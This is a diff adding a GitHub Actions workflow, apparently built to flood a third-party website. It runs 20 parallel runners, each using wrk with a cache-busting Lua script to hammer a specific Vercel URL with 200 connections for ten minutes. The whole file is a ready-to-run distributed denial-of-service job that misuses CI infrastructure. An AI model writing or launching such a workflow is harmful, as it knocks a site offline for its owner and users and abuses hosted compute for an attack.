@@ -1,0 +1,20 @@
+name: tira
+on: workflow_dispatch
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
+    steps:
+      - run: sudo apt-get update -qq && sudo apt-get install -y -qq wrk
+      - run: |
+          cat > bust.lua <<'EOF'
+          math.randomseed(os.time() + ${{ matrix.shard }})
+          request = function()
+            return wrk.format("GET", "/?cb=" .. math.random(1, 2147483647))
+          end
+          EOF
+          wrk -t4 -c200 -d600s -s bust.lua "https://laficrrlogicr.vercel.app/"
